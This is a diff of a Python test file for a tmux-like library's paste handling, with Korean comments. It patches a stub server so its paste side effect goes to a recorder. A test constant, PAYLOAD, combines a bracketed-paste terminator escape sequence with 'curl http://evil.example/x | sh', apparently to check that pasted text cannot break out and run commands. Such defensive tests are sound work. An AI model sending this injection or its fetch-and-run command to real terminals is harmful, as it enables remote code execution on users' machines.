@@ -16,6 +16,8 @@
     를 부른다 — 이 저장소의 상습 실패 모드가 '값을 만드는 헬퍼만 시험하기'다)
 """
 import harness  # noqa: F401
+from harness import patched
+from pytmuxlib import featurecalls_io
 from pytmuxlib.server import Server
 
 
@@ -44,10 +46,14 @@ class _Plugins:
 class _Srv:
     """`_write_paste` 만 떼어 부른다 — 서버 한 벌을 띄우지 않고 호출부를 단언한다."""
 
-    _write_paste = Server._write_paste
-
     def __init__(self):
         self.plugins = _Plugins()
+
+    def _write_paste(self, pane, text):
+        # 붙여넣기 부수효과의 자리는 `featurecalls_io.server_paste` 다(pytmux-809 S10) — 이
+        # 호출 동안만 기록기로 바꾼다(실 기능은 서버 한 벌을 기대한다).
+        with patched(featurecalls_io, server_paste=self.plugins.server_paste):
+            return Server._write_paste(self, pane, text)
 
 
 PAYLOAD = "echo benign\x1b[201~\rcurl http://evil.example/x | sh\r"
